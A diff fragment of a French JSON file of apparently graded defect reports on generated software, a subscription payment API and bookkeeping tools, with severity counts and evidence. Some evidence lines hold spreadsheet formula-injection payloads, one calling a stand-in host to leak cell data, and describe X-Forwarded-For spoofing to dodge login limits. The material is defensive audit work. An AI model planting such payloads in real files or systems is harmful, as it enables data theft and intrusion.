+      "preuve": "Pour l'abonnement 1 (2990 centimes), montant 9007199254740991 et montant 1 sont acceptés en 201 et journalisés. Aucun appel ne permet d'annuler ou de corriger."
+     },
+     {
+      "titre": "La limite de 5 échecs ne protège pas un compte : elle est par adresse IP et par compte",
+      "gravite": "moyen",
+      "preuve": "Avec TRUST_PROXY=1 et l'adresse cliente simulée par X-Forwarded-For : 200 mots de passe faux sur gerance@exemple.test depuis 50 adresses donnent 200 réponses 401 et aucun 429. Le README annonce 429 « après 5 échecs sur un compte »."
+     },
+     {
+      "titre": "Changer l’email ne demande pas le mot de passe : un jeton volé suffit à prendre le compte",
+      "gravite": "moyen",
+      "preuve": "PUT /moi {email: voleur@exemple.test} avec le seul jeton répond 200, sans redemander le mot de passe. Aucune route de déconnexion, de révocation ou de changement de mot de passe n'existe ; le jeton reste valable 12 h."
+     },
+     {
+      "titre": "La connexion exige la casse exacte de l'email",
+      "gravite": "moyen",
+      "preuve": "POST /connexion avec Lina@exemple.test et le bon mot de passe répond 401, alors que PUT /moi considère les adresses identiques quelle que soit la casse. Un clavier de téléphone qui met une majuscule bloque le client."
+     },
+     {
+      "titre": "/sante répond ok alors qu'aucun paiement ne peut être enregistré",
+      "gravite": "moyen",
+      "preuve": "Démarré avec JOURNAL=/nexiste/pas.jsonl, le serveur démarre et GET /sante répond 200 {ok:true} ; le dossier n'est vérifié qu'au premier paiement, qui échoue en 500 (couvert par les tests livrés)."
+     },
+     {
+      "titre": "Des connexions correctes simultanées sont refusées en 429",
+      "gravite": "mineur",
+      "preuve": "10 POST /connexion simultanés avec le bon mot de passe : 5 réponses 200, 5 réponses 429. Les essais en cours sont comptés comme des échecs."
+     },
+     {
+      "titre": "Un téléphone sans aucun chiffre est accepté",
+      "gravite": "mineur",
+      "preuve": "PUT /moi répond 200 et enregistre « ...... », « (((((( », « ------ » ou six espaces."
+     },
+     {
+      "titre": "PUT /moi répond 200 sans rien modifier quand la saisie n'est pas comprise",
+      "gravite": "mineur",
+      "preuve": "Corps `telephone=0611223344` en application/x-www-form-urlencoded, ou champ JSON `téléphone` : réponse 200 avec l'ancienne valeur, aucune erreur."
+     },
+     {
+      "titre": "L'email accepte des caractères de contrôle, d'inversion de texte et des balises",
+      "gravite": "mineur",
+      "preuve": "PUT /moi {email: \"a\\u0000\\u202e<b>@x.y\"} répond 200 et renvoie la valeur telle quelle ; tout écran ou export qui l'affiche en hérite."
+     }
+    ]
+   },
+   {
+    "grave": 2,
+    "moyen": 4,
+    "mineur": 9,
+    "defauts": [
+     {
+      "titre": "Les comptes de démonstration, au mot de passe écrit dans les tests, sont actifs dans l'API livrée",
+      "gravite": "grave",
+      "preuve": "serveur.js lancé avec des secrets neufs : lina@exemple.test / velo-2026 (publié dans test/api.test.js, comme marc / nage-2026) ouvre une session et GET /abonnements/1 répond 200. Les empreintes sont codées en dur dans serveur.js et aucun réglage ne désactive ces comptes. Gênant dès que ces comptes ne sont pas de vrais abonnés voulus : quiconque a le code peut entrer et modifier la fiche."
+     },
+     {
+      "titre": "Après une écriture partielle du journal, le paiement suivant répond 201 mais sa ligne est illisible",
+      "gravite": "grave",
+      "preuve": "Disque plein simulé avec prlimit --fsize=1000 sur un journal presque plein : POST /paiements -> 500, mais un début de ligne reste ({\"id\":...,\"montant\":299). Après redémarrage sans limite, le paiement suivant -> 201 et sa ligne est collée à ce fragment : JSON.parse échoue. Un paiement confirmé est perdu pour toute lecture ligne à ligne."
+     },
+     {
+      "titre": "Un paiement renvoyé deux fois est enregistré deux fois (aucune clé d'idempotence)",
+      "gravite": "moyen",
+      "preuve": "Deux POST /paiements identiques {abonnement:1, montant:2990} -> deux 201, deux id, deux lignes dans le journal. Une application mobile qui réessaie après une coupure réseau crée un doublon. La documentation ne promet pas de déduplication."
+     },
+     {
+      "titre": "Derrière un proxy, la limite de connexion devient commune à tous : n'importe qui peut bloquer le gérant ou un abonné",
+      "gravite": "moyen",
+      "preuve": "trust proxy n'est pas réglé. 11 échecs sur gerance@ avec des X-Forwarded-For différents, puis le bon mot de passe avec une autre adresse annoncée -> 429. En local cela simule un proxy (HTTPS, hébergeur) : toutes les requêtes ont alors la même IP. Sans proxy, le défaut ne se produit pas pour des IP réellement différentes."
+     },
+     {
+      "titre": "PUT /moi accepte des téléphones et des emails manifestement invalides",
+      "gravite": "moyen",
+      "preuve": "Réponses 200 et valeur enregistrée pour telephone '      ', '......', '((((((' et pour email 'a\\u0000<b>@x..y' (octet nul compris). La documentation promet 400 pour une valeur invalide. Avec un tel email, l'abonné devra le retaper à l'identique pour se connecter."
+     },
+     {
+      "titre": "/sante répond ok alors qu'aucun paiement ne peut être enregistré",
+      "gravite": "moyen",
+      "preuve": "Démarrage avec JOURNAL=/nulle/part : le serveur affiche « API prête » et GET /sante -> 200 {ok:true}, sans avertissement. Le dossier n'est vérifié qu'au premier paiement, qui répond 500."
+     },
+     {
+      "titre": "Aucun plafond global sur les essais de connexion depuis une même adresse",
+      "gravite": "mineur",
+      "preuve": "100 connexions depuis la même IP avec 100 emails différents : 100 réponses 401, aucun 429. Conforme au texte (limite par IP et email), mais permet d'essayer un mot de passe courant sur beaucoup de comptes et de faire calculer scrypt sans limite."
+     },
+     {
+      "titre": "POST /paiements accepte un montant démesuré, sans rapport avec la formule",
+      "gravite": "mineur",
+      "preuve": "{abonnement:1, montant:9007199254740991} -> 201 et ligne enregistrée, pour une formule à 2990 centimes. Conforme au texte (« entier positif »), mais une faute de frappe passe et aucun appel ne permet de l'annuler."
+     },
+     {
+      "titre": "Des connexions simultanées avec le bon mot de passe reçoivent 429",
+      "gravite": "mineur",
+      "preuve": "15 POST /connexion corrects en parallèle pour marc@ : 10 réponses 200 et 5 réponses 429, sans aucun échec préalable. La documentation annonce 429 après 10 échecs."
+     },
+     {
+      "titre": "PUT /moi répond 200 sans rien changer si le corps n'est pas déclaré en JSON",
+      "gravite": "mineur",
+      "preuve": "PUT /moi avec telephone=0611111111 en application/x-www-form-urlencoded -> 200 et l'ancienne fiche. Le prestataire mobile peut croire la modification faite."
+     },
+     {
+      "titre": "Les réponses contenant des données personnelles n'interdisent pas la mise en cache",
+      "gravite": "mineur",
+      "preuve": "GET /abonnements/1 authentifié : ETag présent, aucun en-tête Cache-Control: no-store."
+     },
+     {
+      "titre": "Le journal des paiements est créé lisible par tous les comptes de la machine",
+      "gravite": "mineur",
+      "preuve": "Après un premier paiement, stat du fichier : 644 (avec le umask courant)."
+     },
+     {
+      "titre": "Le schéma « bearer » en minuscules est refusé",
+      "gravite": "mineur",
+      "preuve": "Authorization: bearer <jeton valide> -> 401 « connexion requise », alors que le nom du schéma HTTP est insensible à la casse. La documentation écrit « Bearer »."
+     },
+     {
+      "titre": "La fiche du gérant est servie comme un abonnement",
+      "gravite": "mineur",
+      "preuve": "GET /abonnements/3 par le gérant -> 200 {formule:null, montant:0}, alors que POST /paiements sur 3 répond « abonnement inconnu »."
+     },
+     {
+      "titre": "La suite de tests échoue par moments (port tiré au hasard)",
+      "gravite": "mineur",
+      "preuve": "npm test répété : 1 échec sur 17 au premier passage (cause non relevée), 3 passages réussis, puis un nouvel échec avec « listen EADDRINUSE 0.0.0.0:35000 »."
+     }
+    ]
+   }
+  ]
+ },
+ "compta": {
+  "rapide": [
+   {
+    "grave": 4,
+    "moyen": 5,
+    "mineur": 5,
+    "defauts": [
+     {
+      "titre": "Un virement qui règle deux factures avec un écart est annoncé « déjà réglé », et les deux factures restent à relancer",
+      "gravite": "grave",
+      "preuve": "Relevé de décembre sur une copie : « VIR ECOLE DES TILLEULS FV-2026-117 ET MAIRIE FV-2026-113 », 830,00 € pour 835,20 € dus, aucune des deux payée. Résultat : « pièce citée déjà réglée : double paiement ? », 830 € en 471, puis « Pas encore encaissé » pour 547,20 € et 288,00 €. Cause : comptes_atelier.py, ligne 313, passe avant la ligne 315. Risque : relancer des clients qui ont payé."
+     },
+     {
+      "titre": "Une facture d'un nouveau fournisseur au numéro déjà utilisé est écartée comme « déjà comptée »",
+      "gravite": "grave",
+      "preuve": "Copie où les pièces de novembre sont retirées (comptabilite/2026-11 gardé). Facture « Visserie du Quai » n° 2207, 600,00 € TTC, payée en décembre : pieces.csv dit « hors période ; déjà comptée en 2026-11 » (le 2207 de novembre est celui de Gommerie). Charge et 100,00 € de TVA absents, paiement en 471 « origine à justifier ». L'historique est comparé sur le seul numéro."
+     },
+     {
+      "titre": "La même facture d'achat sous un autre numéro est comptée deux fois sans aucune alerte",
+      "gravite": "grave",
+      "preuve": "Copie de la facture Cyclopièces 88410 (même date, 377,40 €) numérotée 88411 : les deux sont « retenue », charge 314,50 € et TVA 62,90 € comptées deux fois, rien dans a-valider.md sur un doublon. compta.py controle le signale (« 88411 et 88410 : même tiers, même montant… Doublon ? ») mais comptes_atelier.py ne lance que l'export."
+     },
+     {
+      "titre": "Une ancienne facture une fois payée est de nouveau présentée comme à payer le mois suivant",
+      "gravite": "grave",
+      "preuve": "Cyclopièces 88197 (171,60 €) payée sur le relevé de décembre, puis traitement de janvier 2027 : a-valider.md redit « aucun paiement sur ce relevé… Sinon la payer ». Le paiement de décembre n'est pas mémorisé pour cette pièce. Risque de payer deux fois."
+     },
+     {
+      "titre": "Les lignes d'une facture de vente ne sont jamais recalculées : un total faux passe",
+      "gravite": "moyen",
+      "preuve": "Facture de test FV-2026-118 avec une ligne « 6 x 45,00 = 270,00 » et un Total HT de 100,00 € : « retenue » à 120,00 € TTC, aucune remarque. Le client serait sous-facturé et la TVA fausse."
+     },
+     {
+      "titre": "Une erreur sur une facture de vente de l'atelier est traitée comme une erreur de fournisseur",
+      "gravite": "moyen",
+      "preuve": "FV-2026-119 : HT 100 + TVA 20, total imprimé 130, le client paie 130. Message : « Club Deux FV-2026-119 : total faux, 130,00 payés pour 120,00 » puis « Demander au fournisseur une facture rectifiée et le remboursement ». C'est à l'atelier de corriger sa facture et de rembourser le client."
+     },
+     {
+      "titre": "Le mot « logiciel » sur une facture normale déclenche une accusation de manipulation",
+      "gravite": "moyen",
+      "preuve": "Facture Papeterie dont l'objet est « Licence logiciel de caisse » : alerte Important « contient un ordre adressé au logiciel… qui a pu y ajouter cette phrase ; prévenir le fournisseur ». Le filtre (ligne 106) réagit aussi à « valider » ou « assistant »."
+     },
+     {
+      "titre": "Un retrait d'espèces est annoncé comme une remise, avec une TVA négative",
+      "gravite": "moyen",
+      "preuve": "Ligne « RETRAIT ESPECES DAB », -100,00 € : « Remise d'espèces de -100,00 € … -16,67 € de TVA seraient alors à ajouter »."
+     },
+     {
+      "titre": "À la première facture de 2027, l'outil réclame les factures 2 à 110",
+      "gravite": "moyen",
+      "preuve": "FV-2027-001 ajoutée à côté des factures 2026, janvier traité : « Numéros de facture de vente manquants : 2, 3, 4, … 110 » en Important. Le contrôle mélange les années."
+     },
+     {
+      "titre": "Une facture réglée en deux fois garde une alerte « écart » alors qu'elle est soldée",
+      "gravite": "mineur",
+      "preuve": "FV-2026-113 payée 200,00 € puis 347,20 € en décembre : a-valider.md affiche toujours en Important « banque 200,00, pièce(s) 547,20, écart -347,20 »."
+     },
+     {
+      "titre": "Un texte commençant par « = » venu d'une facture arrive tel quel dans les CSV et l'export",
+      "gravite": "mineur",
+      "preuve": "Fournisseur nommé =HYPERLINK(\"http://example.invalid/x\";\"voir\") : la formule est recopiée dans pieces.csv, journal.csv et export-comptable.txt. Un tableur peut l'exécuter à l'ouverture (ouverture en tableur non testée)."
+     },
+     {
+      "titre": "Un relevé avec point des milliers arrête le programme sur une trace Python",
+      "gravite": "mineur",
+      "preuve": "SOLDE INITIAL écrit « 3.180,53 » : traceback « ValueError: montant illisible », sans nom de fichier ni numéro de ligne, aucun fichier du mois produit."
+     },
+     {
+      "titre": "Les alertes de novembre déjà traitées reviennent chaque mois",
+      "gravite": "mineur",
+      "preuve": "Décembre sans aucune nouvelle pièce : « Ce qui cloche » reprend en Important la note trouvée dans le scan Gommerie et la facture 88197, plus le doublon Gommerie 2207. Les nouveaux problèmes se noient dans les anciens."
+     },
+     {
+      "titre": "Faute d'accord « 1 jours » dans les relances",
+      "gravite": "mineur",
+      "preuve": "Facture de test datée du 29/11 : « (facture de 1 jours) » dans a-valider.md."
+     }
+    ]
+   },
+   {
+    "grave": 3,
+    "moyen": 8,
+    "mineur": 4,
+    "defauts": [
+     {
+      "titre": "Vente de marchandise hors des trois mots-clés traitée comme un service : TVA reportée à tort",
+      "gravite": "grave",
+      "preuve": "Ajout FV-2026-118 « Selle cuir » 50,00 HT, impayée : écrite en 706 et sa TVA de 10,00 en 4458 (attente) au lieu de 707/44571, donc absente de la TVA du mois, sans alerte. À l'inverse, « Réparation crevaison pneu » 15,00 part en 707 avec TVA exigible à la facture. Seuls « câble », « cassette », « pneu » sont reconnus (reglages.json)."
+     },
+     {
+      "titre": "saisie.csv acceptée sans contrôle : montants et sens faux comptabilisés",
+      "gravite": "grave",
+      "preuve": "HT « 1.250 », TVA « 250 » : HT enregistré 1,25, TVA déductible 250,00, crédit de TVA porté de 152,29 à 402,29. HT 10,00 avec TVA 200,00 : accepté. Sens « Vente » (majuscule) : la vente est passée en achat (471 / 401, « fournisseur nouveau »). Seule remarque sur la pièce saisie : « à relire » (et « fournisseur nouveau » dans le dernier cas)."
+     },
+     {
+      "titre": "Règlement en espèces saisi deux fois compté deux fois : « À encaisser » négatif",
+      "gravite": "grave",
+      "preuve": "Deux lignes identiques FV-2026-113;547,20 dans reglements.csv : deux écritures de caisse (1 094,40), tuile « À encaisser -259,20 € », reste -547,20 sur la Mairie. Rien dans « Ce qui cloche »."
+     },
+     {
+      "titre": "Les points non réglés de novembre disparaissent du mois suivant",
+      "gravite": "moyen",
+      "preuve": "Décembre lancé avec un relevé d'essai : « Ce qui cloche » est vide et le tableau de bord affiche « Compte d'attente (471) du mois : 0,00 € », alors que les 60,00 € d'espèces de novembre restent en 471 sans justificatif ni TVA."
+     },
+     {
+      "titre": "Compte d'attente : des montants inexpliqués opposés s'annulent",
+      "gravite": "moyen",
+      "preuve": "Relevé avec VIR INCONNU +500,00 et CB INCONNU -500,00 : le tableau de bord annonce « 0,00 € reçus ou versés sans explication », alors que 1 000 € de mouvements sont sans pièce."
+     },
+     {
+      "titre": "Relancer un mois efface les cases cochées et les notes de a-valider.md",
+      "gravite": "moyen",
+      "preuve": "Trois cases cochées et une note ajoutée, puis même commande : 0 case cochée, note disparue. Le mode d'emploi demande pourtant de « régler a-valider.md », et ajouter un fournisseur ou un règlement oblige à relancer."
+     },
+     {
+      "titre": "Le remboursement d'un avoir à un client n'est jamais rapproché",
+      "gravite": "moyen",
+      "preuve": "Avoir AV-2026-010 de 24,00 et débit « VIR ASSO ROUE LIBRE AVOIR 010 » -24,00 : « aucune facture trouvée », montant en 471, et l'avoir reste listé « -24,00 € (à encaisser) »."
+     },
+     {
+      "titre": "Rapprochement sans contrôle des soldes : la banque du journal ne correspond pas au relevé",
+      "gravite": "moyen",
+      "preuve": "Somme du compte 512 dans journal.csv : -940,02, contre 3 180,53 au relevé. Le solde initial de 4 120,55 n'est repris ni au journal ni dans l'export, et rapprochement.csv ne donne aucun solde de départ, d'arrivée ou écart."
+     },
+     {
+      "titre": "Facture d'origine modifiée : les comptes sont réécrits et l'alerte reste dans le terminal",
+      "gravite": "moyen",
+      "preuve": "FV-2026-113 passée de 456,00 à 356,00 HT puis relance : ventes 1 306,03 au lieu de 1 406,03 dans toutes les sorties. « ALERTE originaux modifiés » est seulement imprimée ; aucun fichier produit (à valider, tableau de bord, export) ne la mentionne."
+     },
+     {
+      "titre": "Tout débit contenant « FRAIS » est classé en frais bancaires",
+      "gravite": "moyen",
+      "preuve": "Débit « CB FRAISSE QUINCAILLERIE » -80,00 sans facture : passé en 627 avec « justifié par le relevé ; demander le relevé de frais de la banque » au lieu d'un achat sans justificatif."
+     },
+     {
+      "titre": "Ligne de saisie.csv au nom de fichier inexact ignorée en silence",
+      "gravite": "moyen",
+      "preuve": "Ligne pointant vers pieces/achats/absent.pdf, 100,00 HT : programme terminé normalement, achat absent des comptes, aucun message."
+     },
+     {
+      "titre": "Facture fournisseur d'octobre impayée absente des sommes à payer",
+      "gravite": "mineur",
+      "preuve": "Cyclopièces 88197 (171,60 €, 27/10) : signalée « hors des comptes, aucun paiement », mais absente de « Pas encore réglé » dans le tableau de bord et a-valider.md. La dette peut être oubliée."
+     },
+     {
+      "titre": "Saisie ou réglage mal formé : arrêt sur une trace Python",
+      "gravite": "mineur",
+      "preuve": "Date « 2026-11-05 » dans saisie.csv : ValueError « does not match format ». Fournisseur sans « nature » dans reglages.json : KeyError: 'nature'. Aucun message ne dit quoi corriger."
+     },
+     {
+      "titre": "Contrôle des mentions des factures limité au mot SIREN/SIRET",
+      "gravite": "mineur",
+      "preuve": "Avec une ligne SIREN ajoutée à chaque vente, l'alerte disparaît entièrement, alors que le numéro de TVA et l'échéance manquent toujours."
+     },
+     {
+      "titre": "Protection contre les formules de tableur incomplète (préfixe « - »)",
+      "gravite": "mineur",
+      "preuve": "Facture dont le fournisseur est « -2+3+cmd|calc » : écrit tel quel dans pieces.csv ; seuls =, + et @ sont neutralisés."
+     }
+    ]
+   }
+  ],
+  "equipe": [
+   {
+    "grave": 4,
+    "moyen": 3,
+    "mineur": 3,
+    "defauts": [
+     {
+      "titre": "Une ligne de facture contenant « logiciel » (ou « instructions ») est prise pour une consigne cachée : la pièce n'est pas comptée",
+      "gravite": "grave",
+      "preuve": "Sur une copie, FV-2026-118 « Mise à jour logiciel moteur » 30,00 HT / 36,00 TTC, puis « python3 comptes.py 2026-11 » : statut « à vérifier », TTC ramené à 0,00, vente et TVA absentes, contrôle en DÉFAUT. anomalies.md dit de demander « qui a écrit la phrase ». Même effet sur un achat « Carnets d’instructions et étiquettes » : Achats HT passe de 1471,56 à 1459,07. Cause : outils/lecture.py, motif CONSIGNE, qui retire la ligne avant la lecture."
+     },
+     {
+      "titre": "La TVA d'un achat de marchandises non encore payé n'est pas déduite",
+      "gravite": "grave",
+      "preuve": "Sur une copie, retrait du paiement de Cyclopièces 88410 (transmissions et câbles) et soldes du relevé recalculés : les 62,90 vont en 4458 au lieu de 44566, la TVA déductible tombe de 294,30 à 231,40. Pour des biens, la TVA se déduit dès la livraison ou la facture, sans attendre le paiement. comptes.py (ecritures) applique la règle du paiement à tous les achats."
+     },
+     {
+      "titre": "Les factures d'un mois antérieur non réglées disparaissent de « À payer » et « À encaisser »",
+      "gravite": "grave",
+      "preuve": "Livré : le tableau de bord affiche « À payer 0,00 » et « Aucune facture fournisseur en attente », alors que Cyclopièces 88197 (171,60, du 27/10) est dans le dossier et absente du relevé. De même, une facture client du 29/11 ajoutée après le traitement de novembre, puis décembre lancé : « non comptée », À encaisser reste à 835,20 au lieu de 955,20, et le geste proposé pour cette vente est « la payer sinon »."
+     },
+     {
+      "titre": "Un article vendu hors de la liste de mots (batterie) est classé en service : sa TVA n'est pas déclarée tant qu'il n'est pas payé",
+      "gravite": "grave",
+      "preuve": "Facture « Batterie vélo électrique » 400,00 HT, impayée : écritures en 706 et 80,00 de TVA en 4458 au lieu de 44571. La TVA exigible reste à 142,01 au lieu de 222,01. Le point signalé (« service ou marchandise ? ») ne dit pas que la TVA du mois en dépend."
+     },
+     {
+      "titre": "controle.txt affirme qu'aucun règlement n'a été trouvé pour OutilPro, pourtant payé 308,80",
+      "gravite": "moyen",
+      "preuve": "controle.txt livré : « À REVOIR F7719 (OutilPro, 298,80) : aucun règlement trouvé », alors que rapprochement.csv montre le débit de 308,80 du 18/11 sur F7719. outils/compta.py ignore les lignes « à vérifier ». Le comptable ou la personne risque de payer une seconde fois."
+     },
+     {
+      "titre": "a-valider.md est livré comme « vos notes » : il n'est jamais mis à jour et sa numérotation diffère du tableau de bord",
+      "gravite": "moyen",
+      "preuve": "Premier lancement sur une copie, sans rien avoir écrit : « a-valider.md contient vos notes : il n'a pas été touché ». Après ajout d'une facture et relance, il garde l'ancienne liste. Il numérote A1 à A13 (A1 = OutilPro) quand le tableau de bord, qui pointe vers lui, numérote P1 à P13 (OutilPro = P4)."
+     },
+     {
+      "titre": "Le remboursement d'un trop-payé sans numéro de facture ne solde jamais le trop-payé",
+      "gravite": "moyen",
+      "preuve": "Décembre avec « VIR OUTILPRO REMBOURSEMENT » +10,00 : classé « à vérifier » en 471, reprise.csv garde F7719 à -10,00. Le tableau demande de « confirmer avec le comptable », mais aucune saisie prévue ne permet d'enregistrer cette confirmation : le solde reste reporté."
+     },
+     {
+      "titre": "reglements-hors-banque.csv refuse « 60 » et répond « 'date' » à un en-tête un peu différent",
+      "gravite": "mineur",
+      "preuve": "Les montants « 60 » et « 60.00 » donnent « Règlement ignoré : montant illisible (attendu : 1 234,56) ». Avec l'en-tête « Date;Pièce;Montant;Mode » ou des virgules comme séparateur, le seul message est « Règlement ignoré : 'date' », incompréhensible. La facture reste « à encaisser »."
+     },
+     {
+      "titre": "Ajouter les mentions demandées aux factures déclenche une alerte « peut changer la somme due »",
+      "gravite": "mineur",
+      "preuve": "Sous le total de FV-2026-113, ajout de l'échéance, des pénalités de retard, de l'indemnité de 40 € et du SIREN, comme le demande le point sur le modèle de facture : nouveau point « contient du texte après le total. Le lire : il peut changer la somme due ». Toute facture complétée ainsi serait signalée."
+     },
+     {
+      "titre": "Les CSV sont écrits en UTF-8 sans BOM : accents probablement illisibles à l'ouverture dans Excel",
+      "gravite": "mineur",
+      "preuve": "Les trois premiers octets de pieces.csv sont « pie » (70 69 65), sans BOM, et le fichier contient « à vérifier », « Voltéa », « Hôtel ». L'affichage dans Excel lui-même n'a pas été essayé."
+     }
+    ]
+   },
+   {
+    "grave": 1,
+    "moyen": 6,
+    "mineur": 4,
+    "defauts": [
+     {
+      "titre": "La banque à l'ouverture n'a pas de contrepartie : balance et export déséquilibrés, vraie balance du comptable refusée",
+      "gravite": "grave",
+      "preuve": "Sur la livraison telle quelle, la colonne solde_ouverture de balance.csv totalise 4 120,55 € et solde_fin aussi 4 120,55 €, au lieu de 0. L'export ne contient aucune écriture d'ouverture du compte 512 : son solde 512 reconstitué vaut -940,02 € au lieu de 3 180,53 €. Une ligne solde-ouverture équilibrée avec la banque (108 = -4120,55, le 512 étant exclu comme le demande le mode d'emploi) est rejetée : « Les soldes d'ouverture saisis ne s'équilibrent pas »."
+     },
+     {
+      "titre": "Quand le total imprimé diffère de HT + TVA, l'outil remplace le montant dû",
+      "gravite": "moyen",
+      "preuve": "Facture Voltéa passée à 93,40 € (HT 86,17 + TVA 17,23 inchangés, cas d'une remise) et débit bancaire de 93,40 € : le paiement exact n'est pas rapproché, part en 471, la facture reste « à payer 103,40 € » et le message parle d'un trop-payé. Sur une facture de vente à 130,00 € pour HT + TVA = 120,00 €, l'encaissement attendu devient 120,00 € et le conseil est de demander une facture rectifiée et un remboursement, alors que c'est la facture de l'atelier."
+     },
+     {
+      "titre": "Une facture avec une quantité décimale (1,5 heure) est écartée avec un motif faux",
+      "gravite": "moyen",
+      "preuve": "FV-2026-118 : « Main d'oeuvre 1,5 x 40,00 60,00 » et « Câble 1 x 10,00 10,00 », total HT 70,00. Résultat : « Pièce non comptée … La somme des lignes (10,00 €) diffère du total HT (70,00 €) ». La facture est juste, mais elle sort des ventes, de la TVA et des impayés."
+     },
+     {
+      "titre": "La saisie à la main accepte n'importe quelle TVA",
+      "gravite": "moyen",
+      "preuve": "saisir-piece;;;pieces/achats/photo.jpg;A12|20/11/2026|OutilPro|achat|10,00|900,00; est retenue sans alerte : à payer 910,00 €, TVA en attente 760,80 €. Le contrôle des 20 % appliqué aux fichiers texte n'est pas fait."
+     },
+     {
+      "titre": "banque-compte accepte un compte de TVA ou un compte inexistant sans alerte",
+      "gravite": "moyen",
+      "preuve": "Sur la remise d'espèces de 60 €, la valeur 44571 est acceptée : les 60 € entiers deviennent de la TVA collectée et le crédit de TVA passe de 152,29 € à 92,29 €. Les valeurs 999, 581 (faute pour 580) et 401100 sont acceptées aussi, et l'alerte disparaît."
+     },
+     {
+      "titre": "Un achat de matériel de 2 400 € HT est passé en petit outillage sans alerte",
+      "gravite": "moyen",
+      "preuve": "Facture OutilPro modifiée à 2 400,00 HT / 480,00 TVA / 2 880,00 TTC : écriture en 6063 (charge), résultat -2 292,73 €, aucune alerte d'immobilisation. La question 4 de a-valider.md continue d'affirmer « sous le seuil de 500 € HT »."
+     },
+     {
+      "titre": "Les soldes d'ouverture saisis apparaissent comme des mouvements du mois",
+      "gravite": "moyen",
+      "preuve": "Avec quatre lignes solde-ouverture acceptées (401, 4458, 108, 101), balance.csv affiche solde_ouverture 0,00 pour 101 et 108, et met 4 120,55 au crédit du mois et 4 263,55 au débit du mois."
+     },
+     {
+      "titre": "Une pièce rattachée à novembre garde sa date d'octobre dans le journal et l'export",
+      "gravite": "mineur",
+      "preuve": "rattacher;;;pieces/achats/cyclopieces-88197.txt;2026-11; : journal.csv et export-comptable.txt de novembre contiennent l'écriture AC1 datée du 20261027, hors de la période exportée."
+     },
+     {
+      "titre": "L'exemple « réglée en espèces » daté du mois suivant est rejeté tant que ce relevé manque",
+      "gravite": "mineur",
+      "preuve": "regle-hors-banque;12/12/2026;547,20;FV-2026-113;530; (forme donnée par le mode d'emploi), lancé avec le seul relevé de novembre : « La ligne « regle-hors-banque » ne correspond à rien (date, montant, libellé, pièce ou fichier) ». La ligne est pourtant juste."
+     },
+     {
+      "titre": "L'export comptable n'a ni compte auxiliaire ni lettrage",
+      "gravite": "mineur",
+      "preuve": "export-comptable.txt : CompAuxNum, CompAuxLib, EcritureLet et DateLet sont vides sur toutes les lignes 411 et 401. Le comptable ne peut pas suivre les soldes par client ou fournisseur sans tout relettrer à la main."
+     },
+     {
+      "titre": "Les CSV ne neutralisent pas une formule commençant par « - »",
+      "gravite": "mineur",
+      "preuve": "Libellé bancaire remplacé par -2+3+cmd|calc : il est écrit tel quel dans rapprochement.csv, alors que seuls =, + et @ sont préfixés d'une apostrophe. Un tableur l'interpréterait comme une formule."
+     }
+    ]
+   }
+  ],
+  "seul": [
+   {
+    "grave": 8,
+    "moyen": 5,
+    "mineur": 1,
+    "defauts": [
+     {
+      "titre": "La facture Cyclopièces 88197 (octobre) n'entre jamais en comptabilité, même une fois payée",
+      "gravite": "grave",
+      "preuve": "compta.py 2026-11 la laisse hors journal et hors export mais la met dans ouvert.json. Décembre lancé avec --report et un relevé contenant « CB CYCLOPIECES » 171,60 : seules écritures, 512000 et 401000 au débit. La charge de 143,00 € et la TVA déductible de 28,60 € ne sont jamais passées, le compte fournisseur est débité sans facture, et a-regler.md n'en dit rien."
+     },
+     {
+      "titre": "Une facture hors mois déjà payée est annoncée « aucun paiement trouvé… sinon la payer »",
+      "gravite": "grave",
+      "preuve": "Ajout au relevé de novembre de « CB CYCLOPIECES 88197;171,60 » (soldes recalculés). Le journal passe le paiement (écriture 17) et a_payer vaut 0, mais a-regler.md affirme toujours « aucun paiement trouvé sur ce relevé. Sinon la payer » : risque de double paiement. Le message est produit avant le rapprochement."
+     },
+     {
+      "titre": "Un règlement client sans numéro de facture n'est pas rapproché : un client qui a payé est à relancer",
+      "gravite": "grave",
+      "preuve": "Décembre avec --report, ligne « VIR MAIRIE DE BELORME » 547,20 (montant exact, seule facture de ce client) : compte 471 « sans pièce », et dans le même a-regler.md « Mairie de Belorme : 547,20 € non encaissés… relancer »."
+     },
+     {
+      "titre": "Un avoir émis sur une facture déjà payée en entier casse le rapprochement et réclame de l'argent au client",
+      "gravite": "grave",
+      "preuve": "Relevé modifié : l'Association Roue Libre paie 370,80 (FV-2026-111 entière), AV-2026-009 restant à 15,60. Résultat : les 370,80 € partent en 471 « sans pièce » et FV-2026-111 ressort « 355,20 € non encaissés, relancer ». Aucun trop-perçu de 15,60 € n'est signalé."
+     },
+     {
+      "titre": "Une facture de vente présente deux fois est comptée deux fois",
+      "gravite": "grave",
+      "preuve": "Copie de FV-2026-113.txt dans pieces/ventes : TVA collectée 372,41 au lieu de 281,21, écriture et impayé en double (547,20 € listés deux fois). Seul signal : « Trou ou doublon (manquants : []) », sans nommer la facture. Les achats en double sont écartés, pas les ventes."
+     },
+     {
+      "titre": "Les opérations d'un autre mois sont comptabilisées ; sans --releve, décembre reprend le relevé de novembre",
+      "gravite": "grave",
+      "preuve": "Une ligne du 02/12 ajoutée au relevé de novembre est écrite au journal de novembre (écriture 29) sans alerte sur la date. « compta.py 2026-12 --pieces p12 » sans --releve produit un dossier 2026-12 rempli des opérations de novembre (912,04 € reçus et 1 775,86 € payés en 471)."
+     },
+     {
+      "titre": "La TVA « sur les encaissements » omet la TVA des marchandises livrées mais non payées",
+      "gravite": "grave",
+      "preuve": "Le classeur rappelle que les marchandises suivent la livraison, mais le calcul ne prend que les encaissements, sous l'intitulé « (prestations) ». En passant FV-2026-113 (impayée) en marchandise (456,00 € au 707000), la colonne reste à 142,01 € de TVA collectée : les 91,20 € dus manquent."
+     },
+     {
+      "titre": "Le classeur Excel exécute comme formules des textes venus du relevé ou des pièces",
+      "gravite": "grave",
+      "preuve": "Libellé bancaire « =HYPERLINK(\"http://exemple.invalid/?s=\"&E2,\"Voir le virement\") » : cellule de formule active dans Journal, Rapprochement et « À régler » ; « Client : =1+1 » devient une formule dans Journal et Impayés. classeur() ne neutralise pas les chaînes commençant par « = ». Le fichier est destiné au comptable."
+     },
+     {
+      "titre": "Une ligne de vente avec quantité décimale fait planter tout le traitement",
+      "gravite": "moyen",
+      "preuve": "FV-2026-114 avec « 0,5 x 41,66 20,83 » (totaux justes) : AssertionError « Écriture déséquilibrée », traceback Python, aucune alerte lisible. La ligne n'est pas reconnue par l'expression qui attend un entier."
+     },
+     {
+      "titre": "Un achat à un autre taux de TVA ou un fichier texte non UTF-8 arrête tout avec un traceback",
